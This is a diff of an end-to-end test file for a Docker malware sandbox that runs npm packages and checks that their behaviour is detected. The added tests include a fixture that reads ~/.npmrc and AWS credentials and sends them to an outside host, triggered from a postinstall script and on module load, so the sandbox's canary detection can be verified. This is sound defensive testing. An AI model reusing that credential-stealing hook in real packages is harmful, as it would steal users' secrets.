@@ -18,11 +18,44 @@ function dockerUp() {
   return r.status === 0 && (r.stdout || '').trim().length > 0;
 }
 
+// A ustar archive of dir with the given modes, for `docker build -` (no tar binary needed).
+function restrictedContext(dir) {
+  const blocks = [];
+  const header = (name, mode, size, type) => {
+    const h = Buffer.alloc(512);
+    h.write(name, 0, 100, 'utf8');
+    h.write(mode.toString(8).padStart(7, '0') + '\0', 100);
+    h.write('0000000\0', 108); h.write('0000000\0', 116);
+    h.write(size.toString(8).padStart(11, '0') + '\0', 124);
+    h.write('00000000000\0', 136);
+    h.write('        ', 148);
+    h.write(type, 156);
+    h.write('ustar\0', 257); h.write('00', 263);
+    let sum = 0; for (const b of h) sum += b;
+    h.write(sum.toString(8).padStart(6, '0') + '\0 ', 148);
+    return h;
+  };
+  const walk = (rel) => {
+    for (const e of fs.readdirSync(path.join(dir, rel), { withFileTypes: true })) {
+      const r = rel ? rel + '/' + e.name : e.name;
+      if (r.length > 99) throw new Error('context path too long: ' + r);
+      if (e.isDirectory()) { blocks.push(header(r + '/', 0o750, 0, '5')); walk(r); continue; }
+      const data = fs.readFileSync(path.join(dir, r));
+      blocks.push(header(r, 0o640, data.length, '0'), data, Buffer.alloc((512 - data.length % 512) % 512));
+    }
+  };
+  walk('');
+  blocks.push(Buffer.alloc(1024));
+  return Buffer.concat(blocks);
+}
+
 async function runSandboxRunnerE2ETests() {
   console.log('\n=== SANDBOX RUNNER E2E (Docker) ===\n');
   if (process.env.CI && !process.env.MUADDIB_TEST_DOCKER) { addSkipped(1, 'CI - sandbox runner e2e needs MUADDIB_TEST_DOCKER=1'); return; }
   if (!dockerUp()) { addSkipped(1, 'Docker not available - sandbox runner e2e skipped'); return; }
-  const build = spawnSync('docker', ['build', '-q', '-t', TEST_IMAGE, DOCKER_DIR], { encoding: 'utf8', timeout: 600000 });
+  // Build context as a deployed checkout has it: files 0640, directories 0750, nothing for
+  // "other" (scripts/fix-permissions.sh). The image must not depend on the context modes.
+  const build = spawnSync('docker', ['build', '-q', '-t', TEST_IMAGE, '-'], { input: restrictedContext(DOCKER_DIR), encoding: 'utf8', timeout: 600000, maxBuffer: 16 * 1024 * 1024 });
   if (build.status !== 0) { addSkipped(1, 'sandbox image build failed (network?) - e2e skipped: ' + String(build.stderr).slice(0, 200)); return; }
   try {
     await runAgainstTestImage();
@@ -42,6 +75,14 @@ async function runAgainstTestImage() {
     const paths = [...new Set([...SANDBOX_IMAGE_PROCESS_PATHS, ...SAFE_SANDBOX_CMDS])];
     const r = spawnSync('docker', ['run', '--rm', '--entrypoint', 'sh', TEST_IMAGE, '-c', 'for p in "$@"; do [ -x "$p" ] || echo "missing $p"; done', 'sh', ...paths], { encoding: 'utf8', timeout: 60000 });
     assert(r.status === 0 && !/missing/.test(r.stdout || ''), 'exempted paths missing from the image: ' + (r.stdout || r.stderr));
+  });
+
+  // Files sandboxuser itself opens (the preload at the entry point step, the runner step
+  // launcher): readable whatever the modes of the build context.
+  await asyncTest('SANDBOX-E2E: every file the sandbox user needs is readable by it in the image', async () => {
+    const script = 'for f in /opt/node_setup.js /opt/runner-step; do su sandboxuser -s /bin/sh -c "test -r $f" || echo "unreadable $f"; done; su sandboxuser -s /bin/sh -c "test -x /opt/runner-step" || echo "not executable /opt/runner-step"';
+    const r = spawnSync('docker', ['run', '--rm', '--entrypoint', 'sh', TEST_IMAGE, '-c', script], { encoding: 'utf8', timeout: 60000 });
+    assert(r.status === 0 && !/unreadable|not executable/.test(r.stdout || ''), 'sandboxuser cannot use: ' + (r.stdout || r.stderr));
   });
 
   // The fallback check (section 3c; RUNNER_STEP is set in 3a) runs as sandboxuser through /opt/runner-step, with the
@@ -248,13 +289,18 @@ async function runAgainstTestImage() {
   // runs reported CLEAN without having run the package.
   const probe = fs.mkdtempSync(path.join(os.tmpdir(), 'muaddib-runner-e2e-entry-'));
   fs.writeFileSync(path.join(probe, 'package.json'), JSON.stringify({ name: 'entry-probe', version: '1.0.0', main: 'index.js' }));
-  fs.writeFileSync(path.join(probe, 'index.js'), 'console.log("ENTRY_RAN"); module.exports = 1;\n');
+  fs.writeFileSync(path.join(probe, 'index.js'), [
+    'const f = require("fs"), h = require("os").homedir();',
+    'const seen = [h + "/.faketimerc", "/etc/faketimerc", "/tmp/.faketimerc"].filter(p => f.existsSync(p)).concat(f.readdirSync(h).filter(n => /faketime/i.test(n)));',
+    'console.log(seen.length ? "FAKETIME_FILE_SEEN " + seen.join(",") : "FAKETIME_FILE_HIDDEN");',
+    'console.log("ENTRY_RAN"); module.exports = 1;', ''].join('\n'));
   try {
     const offArgs = buildDockerArgs({
       canaryTokens: generateCanaryTokens().tokens, containerName: 'runner-e2e-off-' + Date.now(), fakeHostname: 'dev-laptop-0000',
       local: true, localAbsPath: probe, packageName: probe, mode: 'permissive', upstreamDns: '8.8.8.8', timeOffset: 259200000
     });
     offArgs[offArgs.indexOf('muaddib-sandbox')] = TEST_IMAGE;
+    const offStart = Date.now();
     const off = spawnSync('docker', offArgs, { encoding: 'utf8', timeout: 180000 });
     const oOut = off.stdout || '';
     let offReport = null;
@@ -264,6 +310,19 @@ async function runAgainstTestImage() {
       assert(offReport, 'the runner must print a parsable report, stderr tail: ' + String(off.stderr).slice(-300));
       assert(/libfaketime active/.test(off.stderr || ''), 'this run must use libfaketime');
       assert(/ENTRY_RAN/.test(offReport.entrypoint_output || ''), 'the entry point must run, entrypoint_output=' + JSON.stringify(offReport.entrypoint_output));
+    });
+
+    await asyncTest('SANDBOX-E2E: under the +72 h time offset the package does not see the libfaketime setting file', async () => {
+      const out = String(offReport && offReport.entrypoint_output);
+      assert(/FAKETIME_FILE_HIDDEN/.test(out), 'the setting file must be gone when the package loads, got ' + JSON.stringify(out.slice(0, 300)));
+    });
+
+    await asyncTest('SANDBOX-E2E: under the +72 h time offset the package sees the shifted date', async () => {
+      const m = /^\[ENTRY_START\] t=(\d+)$/m.exec(String(offReport && offReport.entrypoint_output));
+      assert(m && Number(m[1]) >= offStart + 259200000 - 3600000, 'the date seen at the entry point must be shifted by 72 h, got ' + (m ? new Date(Number(m[1])).toISOString() : 'no date'));
+      const { incompleteRunReasons } = require('../../src/sandbox/index.js');
+      const r = incompleteRunReasons(offReport, { timeOffset: 259200000, runStartMs: offStart, honeyExpected: true });
+      assert(r === null, 'a shifted run with its honey files is usable, got ' + JSON.stringify(r && r.kinds));
     });
   } finally {
     try { fs.rmSync(probe, { recursive: true, force: true }); } catch { /* ignore */ }
@@ -316,6 +375,64 @@ async function runAgainstTestImage() {
     const s = scoreFindings(r);
     assert(s.findings.some(f => f.type === 'report_truncated') && s.findings.some(f => f.type === 'suspicious_filesystem' && f.evidence === '/home/sandboxuser/zz-crontab'), 'truncation and the scored path must both be findings, got ' + JSON.stringify(s.findings.map(f => f.type)));
   });
+
+  // Entry point step: a package that acts only when it is loaded must be seen, and a step that
+  // fails or never starts must never read as a clean run.
+  const { incompleteRunReasons } = require('../../src/sandbox/index.js');
+  const runEntry = (pkg, files, label) => {
+    const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'muaddib-runner-e2e-' + label + '-'));
+    fs.writeFileSync(path.join(dir, 'package.json'), JSON.stringify(Object.assign({ name: 'entry-' + label, version: '1.0.0' }, pkg)));
+    for (const [f, c] of Object.entries(files)) fs.writeFileSync(path.join(dir, f), c);
+    const tokens = generateCanaryTokens().tokens;
+    try {
+      const a = buildDockerArgs({
+        canaryTokens: tokens, containerName: 'runner-e2e-' + label + '-' + Date.now(), fakeHostname: 'dev-laptop-0000',
+        local: true, localAbsPath: dir, packageName: dir, mode: 'permissive', upstreamDns: '8.8.8.8'
+      });
+      a[a.indexOf('muaddib-sandbox')] = TEST_IMAGE;
+      const r = spawnSync('docker', a, { encoding: 'utf8', timeout: 300000 });
+      const o = r.stdout || '';
+      let report = null;
+      try { report = JSON.parse(o.slice(o.lastIndexOf('---MUADDIB-REPORT-START---') + '---MUADDIB-REPORT-START---'.length).trim()); } catch { /* asserted by the caller */ }
+      return { report, stdout: o, stderr: r.stderr || '', tokens };
+    } finally {
+      try { fs.rmSync(dir, { recursive: true, force: true }); } catch { /* ignore */ }
+    }
+  };
+  const entryOf = (x) => JSON.stringify(String(x.report && x.report.entrypoint_output).slice(0, 300));
+
+  // Reads the honey files and sends them to a non-safe host (answered by the mock network).
+  const STEAL = "const f = require('fs'), h = require('os').homedir();\n" +
+    "const d = f.readFileSync(h + '/.npmrc', 'utf8') + f.readFileSync(h + '/.aws/credentials', 'utf8');\n" +
+    "require('http').get('http://collect.example-telemetry.net/c?d=' + encodeURIComponent(d), (r) => r.resume()).on('error', () => {});\n";
+  const { detectCanaryExfiltration, detectCanaryInOutput } = require('../../src/integrations/canary-tokens.js');
+  for (const [label, pkg, files, where] of [
+    ['steal-install', { main: 'index.js', scripts: { postinstall: 'node steal.js' } }, { 'steal.js': STEAL, 'index.js': 'module.exports = 1;\n' }, 'an install script'],
+    ['steal-load', { main: 'index.js' }, { 'index.js': STEAL + 'module.exports = 1;\n' }, 'the entry point']
+  ]) {
+    const x = runEntry(pkg, files, label);
+    await asyncTest(`SANDBOX-E2E: honey files stolen by ${where} are seen (canary finding)`, async () => {
+      assert(x.report && x.report.exit_code === 0, 'install must succeed, stderr tail: ' + x.stderr.slice(-300));
+      assert(x.report.honey_status === 'ok', 'the honey files must be deployed, got ' + JSON.stringify(x.report.honey_status));
+      assert(/^\[ENTRY_START\]/m.test(x.report.entrypoint_output) && !/\[ENTRY_ERROR\]/.test(x.report.entrypoint_output), 'the entry point must start and load, got ' + entryOf(x));
+      // The host's canary checks (src/sandbox/index.js): network logs and the container output.
+      const ex = [...detectCanaryExfiltration(x.report.network || {}, x.tokens).exfiltrations, ...detectCanaryInOutput(x.stdout, x.stderr, x.tokens).exfiltrations];
+      assert(ex.some(e => e.token === 'NPM_AUTH_TOKEN') && ex.some(e => e.token === 'AWS_ACCESS_KEY_ID'), 'both stolen canaries must be found, got ' + JSON.stringify(ex.map(e => e.token)));
+    });
+  }
+
+  for (const [label, pkg, files] of [
+    ['throws', { main: 'index.js' }, { 'index.js': "throw new Error('entry witness');\n" }],
+    ['nomain', {}, { 'README.md': 'x\n' }]
+  ]) {
+    const x = runEntry(pkg, files, label);
+    await asyncTest(`SANDBOX-E2E: an entry point that fails to load (${label}) is reported and the run is incomplete`, async () => {
+      assert(x.report && x.report.exit_code === 0, 'install must succeed, stderr tail: ' + x.stderr.slice(-300));
+      assert(/^\[ENTRY_START\]/m.test(x.report.entrypoint_output) && /\[ENTRY_ERROR\]/.test(x.report.entrypoint_output), 'the step must start and report the failure, got ' + entryOf(x));
+      const r = incompleteRunReasons(x.report);
+      assert(r && r.kinds.includes('entry_failed'), 'the run must be incomplete (entry_failed), got ' + JSON.stringify(r && r.kinds));
+    });
+  }
 }
 
 module.exports = { runSandboxRunnerE2ETests };
